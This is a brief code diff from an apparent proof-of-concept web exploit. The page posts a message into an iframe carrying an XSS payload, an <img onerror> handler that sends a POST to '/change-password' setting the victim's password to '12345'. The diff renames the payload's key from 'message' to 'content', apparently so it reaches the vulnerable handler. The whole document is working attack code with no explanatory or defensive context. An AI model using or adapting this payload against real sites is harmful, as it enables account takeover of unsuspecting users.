@@ -5,7 +5,7 @@
   document.getElementById('iframe').onload = function() {
     document.getElementById('iframe').contentWindow.postMessage({
       type: 'alert',
-      message: '<img src=x onerror="fetch(\'/change-password\', {method: \'POST\', headers: {\'Content-Type\': \'application/x-www-form-urlencoded\'}, body: \'new_password=12345\'})">'
+      content: '<img src=x onerror="fetch(\'/change-password\', {method: \'POST\', headers: {\'Content-Type\': \'application/x-www-form-urlencoded\'}, body: \'new_password=12345\'})">'
     }, '*');
    };
   </script>
